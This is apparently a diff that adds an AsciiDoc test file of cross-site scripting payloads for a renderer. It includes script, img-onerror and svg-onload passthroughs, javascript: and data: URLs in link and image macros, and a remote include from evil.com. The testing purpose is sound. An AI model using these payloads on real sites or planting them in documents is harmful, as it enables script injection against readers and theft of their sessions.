@@ -1,0 +1,38 @@
+= Test AsciiDoc XSS
+
+== Passthrough inline
+
+pass:[<img src=x onerror=alert(1)>]
+
+pass:[<script>alert(document.domain)</script>]
+
+pass:[<svg onload=alert(1)>]
+
+++++
+<img src=x onerror=alert(document.domain)>
+++++
+
+++++
+<script>alert(document.domain)</script>
+++++
+
+++++
+<svg onload=alert(1)></svg>
+++++
+
+== Link macros
+
+link:javascript:alert(1)[click me]
+
+link:data:text/html,<script>alert(1)</script>[click]
+
+image:javascript:alert(1)[alt]
+
+== Include directive
+
+include::http://evil.com/xss.adoc[]
+
+== Raw role
+
+[pass]
+<img src=x onerror=alert(1)>
